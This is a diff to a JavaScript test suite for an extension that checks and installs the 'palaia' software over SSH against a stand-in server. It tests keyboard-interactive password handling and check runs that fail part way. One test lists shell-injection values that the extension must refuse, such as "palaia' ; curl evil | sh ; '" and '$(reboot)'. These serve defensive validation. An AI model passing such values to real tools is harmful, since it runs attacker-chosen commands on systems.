@@ -50,9 +50,27 @@ test.after(() => {
  * A stand-in server. `admin` is what the facts command reports; every
  * request it receives lands in `seen`.
  */
-async function startServer({ hostKey, admin = "root", clientKey = null, port = 0 } = {}) {
+const CHECK_OUTPUT =
+  "palaia check: what runs on this server (this check changes nothing).\npalaia check: palaia: not installed.\n" +
+  "palaia check: server: new\npalaia check: options: none\n";
+
+/**
+ * `check`: what palaia's check answers ({ text, code }). `kbd`: the
+ * keyboard-interactive rounds the server asks instead of taking a plain
+ * password (a list of prompt lists). `silentExec`: the server takes exec
+ * requests but never confirms them.
+ */
+async function startServer({
+  hostKey,
+  admin = "root",
+  clientKey = null,
+  port = 0,
+  check = { text: CHECK_OUTPUT, code: 0 },
+  kbd = null,
+  silentExec = false,
+} = {}) {
   const key = hostKey || utils.generateKeyPairSync("ed25519").private;
-  const seen = { connections: 0, auth: [], passwords: [], requests: [], commands: [] };
+  const seen = { connections: 0, auth: [], passwords: [], answers: [], requests: [], commands: [] };
   const allowedPub = clientKey ? utils.parseKey(clientKey.public) : null;
   const server = new Server({ hostKeys: [key] }, (client) => {
     seen.connections += 1;
@@ -63,7 +81,19 @@ async function startServer({ hostKey, admin = "root", clientKey = null, port = 0
       seen.auth.push(ctx.method);
       if (ctx.method === "password") {
         seen.passwords.push(ctx.password);
+        if (kbd) return ctx.reject(["keyboard-interactive"]);
         return ctx.password === PASSWORD && ctx.username === "tester" ? ctx.accept() : ctx.reject();
+      }
+      if (ctx.method === "keyboard-interactive" && kbd) {
+        const rounds = [...kbd];
+        const ask = () => {
+          if (!rounds.length) return ctx.accept();
+          return ctx.prompt(rounds.shift(), (answers) => {
+            seen.answers.push(answers);
+            return answers.length === 1 && answers[0] === PASSWORD ? ask() : ctx.reject();
+          });
+        };
+        return ask();
       }
       if (ctx.method === "publickey" && allowedPub && ctx.key.data.equals(allowedPub.getPublicSSH())) {
         if (!ctx.signature) return ctx.accept();
@@ -91,6 +121,7 @@ async function startServer({ hostKey, admin = "root", clientKey = null, port = 0
         session.on("exec", (accept, _reject, info) => {
           seen.requests.push("exec");
           seen.commands.push(info.command);
+          if (silentExec) return;
           const stream = accept();
           const end = (text, code = 0) => {
             stream.write(text);
@@ -104,7 +135,7 @@ async function startServer({ hostKey, admin = "root", clientKey = null, port = 0
                 `palaia-setup: admin=${admin}\npalaia-setup: curl=yes\npalaia-setup: systemd=yes\n`,
             );
           } else if (cmd.includes("PALAIA_CHECK=1")) {
-            end("palaia check: what runs on this server (this check changes nothing).\npalaia check: palaia: not installed.\npalaia check: server: new\npalaia check: options: none\n");
+            end(check.text, check.code);
           } else if (cmd.includes("palaia-setup: marks")) {
             const offset = Number(/tail -c \+(\d+)/.exec(cmd)[1]) - 1;
             const marks = PAGE_LOG.split("\n").filter((l) => /^ +(Open|Code) /.test(l)).join("\n");
@@ -250,13 +281,12 @@ test("check, install and progress: only the fixed commands, with the password fr
 
     const install = await ext.call("start_install", { name: "memory", cloud: "off" });
     assert.equal(install.isError, false, install.text);
-    const code = /setup code: ([A-Z0-9-]+)/.exec(install.text)[1];
-    assert.match(code, /^[A-HJ-NP-Z2-9]{4}-[A-HJ-NP-Z2-9]{4}-[A-HJ-NP-Z2-9]{4}$/);
+    // The installer makes the setup code; no command carries it (#1093).
     const installCmd = srv.seen.commands.find((c) => c.includes("https://get.palaia.ai |") && !c.includes("CHECK"));
-    assert.equal(
-      installCmd,
-      `sh -c 'curl -fsSL https://get.palaia.ai | PALAIA_SETUP_CODE=${code} PALAIA_TS_HOSTNAME=memory PALAIA_CLOUD=0 sh'`,
-    );
+    assert.equal(installCmd, "sh -c 'curl -fsSL https://get.palaia.ai | PALAIA_TS_HOSTNAME=memory PALAIA_CLOUD=0 sh'");
+    assert.equal(srv.seen.commands.some((c) => /SETUP_CODE/.test(c)), false);
+    assert.doesNotMatch(install.text, /setup code: [A-Z0-9]/);
+    assert.match(install.text, /install_progress until it shows the setup page's address and code/);
 
     const progress = await ext.call("install_progress", { wait_seconds: 0 });
     assert.equal(progress.isError, false, progress.text);
@@ -283,6 +313,7 @@ test("a hostile value or an unknown argument is refused before any connection", 
       ["check_server", { name: "$(reboot)" }],
       ["start_install", { name: "palaia' ; curl evil | sh ; '" }],
       ["start_install", { setup_code: "AAAA-BBBB-CCCC; id" }],
+      ["start_install", { setup_code: "K7QM-R2XD-9FTP" }],
       ["start_install", { cloud: "on; id" }],
       ["start_install", { install_port: "8420 && id" }],
       ["start_install", { command: "id" }],
@@ -478,5 +509,67 @@ test("a wrong password says so in plain words, without the password", async () =
   } finally {
     ext.stop();
     await srv.close();
+  }
+});
+
+test("a check that did not run through never leads to the installer (#1093)", async () => {
+  const cases = [
+    // The download failed: `curl | sh` still ends with 0, sh read nothing.
+    [{ text: "curl: (6) Could not resolve host: get.palaia.ai\n", code: 0 }, /stopped before its last line/],
+    // Cut off half way.
+    [{ text: "palaia check: what runs on this server (this check changes nothing).\n", code: 0 }, /stopped before its last line/],
+    [{ text: CHECK_OUTPUT, code: 1 }, /exit status 1/],
+  ];
+  for (const [check, why] of cases) {
+    const srv = await startServer({ check });
+    const ext = startExtension(settings(srv));
+    try {
+      const res = await ext.call("check_server");
+      assert.equal(res.isError, true, res.text);
+      assert.match(res.text, /the check did not complete/);
+      assert.match(res.text, why);
+      assert.match(res.text, /do not start the installer/);
+      assert.doesNotMatch(res.text, /Then start_install/);
+    } finally {
+      ext.stop();
+      await srv.close();
+    }
+  }
+});
+
+test("keyboard-interactive: the password goes to one hidden prompt, once, and nowhere else (#1093)", async () => {
+  const hidden = (prompt) => ({ prompt, echo: false });
+  // A server that asks the password this way only.
+  let srv = await startServer({ kbd: [[hidden("Password: ")]] });
+  let ext = startExtension(settings(srv));
+  try {
+    const ok = await ext.call("check_server");
+    assert.equal(ok.isError, false, ok.text);
+    assert.deepEqual(srv.seen.answers, [[PASSWORD]]);
+  } finally {
+    ext.stop();
+    await srv.close();
+  }
+  // Password, then a one-time code: the second round gets no answer at all.
+  for (const rounds of [
+    [[hidden("Password: ")], [hidden("Verification code: ")]],
+    [[hidden("Password: "), hidden("Verification code: ")]],
+    [[{ prompt: "Your name: ", echo: true }]],
+  ]) {
+    srv = await startServer({ kbd: rounds });
+    ext = startExtension(settings(srv));
+    try {
+      const res = await ext.call("check_server");
+      assert.equal(res.isError, true, res.text);
+      assert.match(res.text, /asks for more than the password/);
+      assert.equal(res.text.includes(PASSWORD), false);
+      const sent = srv.seen.answers.flat().filter((a) => a === PASSWORD);
+      assert.ok(sent.length <= 1, `password sent ${sent.length} times`);
+      assert.equal(srv.seen.answers.length, rounds[0].length === 1 && rounds[0][0].echo === false ? 1 : 0);
+      assert.deepEqual(srv.seen.commands, []);
+    } finally {
+      ext.stop();
+      await srv.close();
+    }
   }
 });
